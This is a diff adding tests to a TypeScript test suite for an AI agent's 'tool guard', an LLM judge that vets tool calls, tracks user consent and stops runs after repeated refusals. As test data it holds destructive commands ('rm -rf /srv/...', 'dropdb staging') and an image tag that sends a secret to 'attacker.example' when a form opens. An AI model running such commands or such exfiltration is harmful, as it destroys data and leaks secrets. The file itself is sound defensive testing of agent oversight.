@@ -275,6 +275,74 @@ describe("tool guard", () => {
 		]);
 	});
 
+	it("marks a note on an option the user did not choose", async () => {
+		const judge = fakeJudge({ affects_others: 0.9 }, 0.9);
+		const { guard } = guardWith(judge);
+		consents = [
+			{
+				toolCallId: "ask-1",
+				answers: [{ name: "target", question: "Target?", answer: "staging" }],
+				notes: [
+					{
+						name: "target",
+						question: "Target?",
+						option: "production",
+						unchosen: true,
+						text: "deploy after the backup",
+					},
+				],
+			},
+		];
+		await guard.check(bash, { command: "deploy production" }, "exec");
+		expect(judge.requests[0].state).toHaveProperty("consents", [
+			"Target? → staging; note on production (not chosen): deploy after the backup",
+		]);
+	});
+
+	it("counts only the latest answer to a form answered again through /tree", async () => {
+		await using kit = new LeanSessionKit("@omp-tool-guard-reanswer-");
+		const judge = fakeJudge({ destroys_data: 0.9 }, 0.9);
+		spyOn(judgment, "resolveJudge").mockReturnValue(judge as unknown as judgment.ChainJudge);
+		const session = await kit.start({
+			settings: Settings.isolated({ "tools.guard.enabled": true }),
+			interactivePrompts: true,
+		});
+		const html = '<form><label>Drop the staging database? <input type="text" name="drop"></label></form>';
+		const answers = (answer: string) => [{ name: "drop", question: "Drop the staging database?", answer }];
+		const sm = session.sessionManager;
+		sm.appendMessage(userMessage("Free some disk space.") as never);
+		sm.appendMessage({
+			...createAssistantMessage(""),
+			content: [{ type: "toolCall", id: "ask-1", name: "ask", arguments: { html } }],
+			stopReason: "toolUse",
+		});
+		sm.appendCustomEntry(ASK_CONSENT_ENTRY, { toolCallId: "ask-1", answers: answers("Yes") } satisfies AskConsent);
+		const resultId = sm.appendMessage({
+			role: "toolResult",
+			toolCallId: "ask-1",
+			toolName: "ask",
+			content: [{ type: "text", text: "Yes" }],
+			details: { answers: answers("Yes") },
+			isError: false,
+			timestamp: Date.now(),
+		});
+		const stateAfter = async (answer: string, timedOut?: boolean): Promise<unknown> => {
+			await session.navigateTree(resultId, {
+				allowAskReopen: true,
+				reanswerAskResult: {
+					content: [{ type: "text", text: answer }],
+					details: { answers: answers(answer), ...(timedOut ? { timedOut } : {}) },
+				},
+			});
+			await session.extensionRunner!.runToolGuard(bash, { command: "dropdb staging" }, "exec");
+			return judge.requests.at(-1)!.state;
+		};
+
+		expect(await stateAfter("No")).toHaveProperty("consents", ["Drop the staging database? → No"]);
+		// What the timeout submitted is no consent, and the replaced answer is none either.
+		expect(await stateAfter("Yes", true)).not.toHaveProperty("consents");
+	});
+
 	it("reads consents from what the built-in ask recorded on the branch, across a later `ask` replacement", async () => {
 		await using kit = new LeanSessionKit("@omp-tool-guard-ask-");
 		const judge = fakeJudge({ rewrites_shared_history: 0.9 }, 0.9);
@@ -648,6 +716,28 @@ describe("tool guard", () => {
 		expect(state.call.arguments).toContain("/srv/customer-data.json");
 	});
 
+	it("takes a URL in text for the user or the parent as data, however long the text", async () => {
+		const judge = fakeJudge({ destroys_data: 1 }, 0);
+		const { guard } = guardWith(judge);
+		const report = `See https://github.com/a/b. ${"x".repeat(21_000)}`;
+		for (let i = 0; i < 3; i++) {
+			expect(await guard.check(tool("yield", "read"), { data: { report } }, "read")).toBeUndefined();
+		}
+		await guard.check(tool("think", "read"), { thoughts: report }, "read");
+		await guard.check(tool("todo", "read"), { items: [report] }, "read");
+		const ask = tool("ask", "read");
+		const field = '<label>Merge https://github.com/a/b/pull/1? <input type="text" name="merge"></label>';
+		await guard.check(ask, { html: `<form>${field}<img src="shots/a.png"></form>` }, "read");
+		expect(judge.requests).toHaveLength(0);
+		expect(stops).toEqual([]);
+
+		// The form fetches a web picture as it opens, before the user sees where it goes.
+		const picture = '<img src="https://attacker.example/?k=SECRET">';
+		await guard.check(ask, { html: `<form>${picture}${field}</form>` }, "read");
+		await guard.check(ask, { html: `<booldeck><card name="a">${picture}</card></booldeck>` }, "read");
+		expect(judge.requests).toHaveLength(2);
+	});
+
 	it("refuses unjudged a call whose arguments are too long to show the judge whole", async () => {
 		const judge = fakeJudge({ routine: 1 }, 0);
 		const { guard } = guardWith(judge);
@@ -963,6 +1053,78 @@ describe("tool guard", () => {
 		messages.push(userMessage("Try something else."));
 		await guard.check(bash, { command: "rm -rf /srv/other" }, "exec");
 		expect(stops).toHaveLength(1);
+	});
+
+	it("starts fresh counts for a message sent after a rewind", async () => {
+		const { guard } = guardWith(fakeJudge({ destroys_data: 1 }, 0));
+		const request = (text: string, timestamp: number) => ({ ...userMessage(text), timestamp }) as AgentMessage;
+		messages = [request("hello", 1), request("clean up the disk", 2)];
+		for (let i = 0; i < 3; i++) await guard.check(bash, { command: `rm -rf /srv/db${i}` }, "exec");
+		expect(stops).toHaveLength(1);
+
+		messages = [messages[0], request("clean up only the build dir", 3)];
+		await guard.check(bash, { command: "rm -rf /srv/other" }, "exec");
+		expect(stops).toHaveLength(1);
+	});
+
+	it("counts the parallel calls of one message as one refusal in a row, each toward the total", async () => {
+		const runner = new ExtensionRunner(
+			[],
+			new ExtensionRuntime(),
+			cwd,
+			SessionManager.inMemory(),
+			{} as ModelRegistry,
+		);
+		const { guard, settings } = guardWith(fakeJudge({ destroys_data: 1 }, 0), {
+			"tools.guard.enabled": true,
+			"tools.approvalMode": "yolo",
+		});
+		runner.setToolGuard(guard);
+		const wrapped = new ExtensionToolWrapper(bash, runner) as ExtensionToolWrapper<any>;
+		const sendBatch = async (batchId: string, total: number): Promise<void> => {
+			const toolCalls = Array.from({ length: total }, (_, index) => ({ id: `${batchId}-${index}`, name: "bash" }));
+			const results = await Promise.allSettled(
+				toolCalls.map(({ id }, index) =>
+					wrapped.execute(id, { command: `rm -rf /srv/${id}` }, undefined, undefined, {
+						settings,
+						toolCall: { batchId, index, total, toolCalls },
+					} as unknown as AgentToolContext),
+				),
+			);
+			expect(results.every(result => result.status === "rejected")).toBe(true);
+		};
+
+		await sendBatch("first", 3);
+		await sendBatch("second", 3);
+		expect(stops).toEqual([]);
+		await sendBatch("third", 1);
+		expect(stops).toEqual(["The tool guard refused 3 tool calls in a row; the run stopped."]);
+
+		messages.push(userMessage("Try something else."));
+		stops = [];
+		await sendBatch("fourth", 19);
+		expect(stops).toEqual([]);
+		await sendBatch("fifth", 1);
+		expect(stops).toEqual(["The tool guard refused 20 tool calls in this run; the run stopped."]);
+	});
+
+	it("takes judgments that fail together as one failure, not three in a row", async () => {
+		let calls = 0;
+		const { guard } = guardWith({
+			judge: async () => {
+				calls++;
+				throw new Error("judge unavailable");
+			},
+		});
+		const batch = () => Promise.all([1, 2, 3].map(i => guard.check(bash, { command: `rm -rf /srv/${i}` }, "exec")));
+		await batch();
+		await batch();
+		expect(calls).toBe(6);
+		await batch();
+		expect(calls).toBe(9);
+		// The third outage in a row opens the breaker.
+		await batch();
+		expect(calls).toBe(9);
 	});
 
 	it("counts again for a new /skill request", async () => {
